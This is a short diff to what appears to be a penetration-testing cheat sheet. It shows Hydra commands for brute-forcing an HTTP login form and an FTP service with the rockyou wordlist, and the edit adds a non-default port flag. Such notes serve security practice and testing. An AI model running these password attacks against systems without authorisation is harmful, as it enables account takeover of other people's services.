@@ -2,7 +2,7 @@
 `hydra -l name -P rockyou.txt $ip http-post-form "/login:username=^USER^&password=^PASS^:F=incorrect" -V`
 
 ### ftp
-`hydra -t 4 -l name -P rockyou.txt -vV $ip ftp`
+`hydra -t 4 -l name -P rockyou.txt -vV $ip ftp -s non-default-port`
 
 `-t 4` 4 are parallel connections per target
 
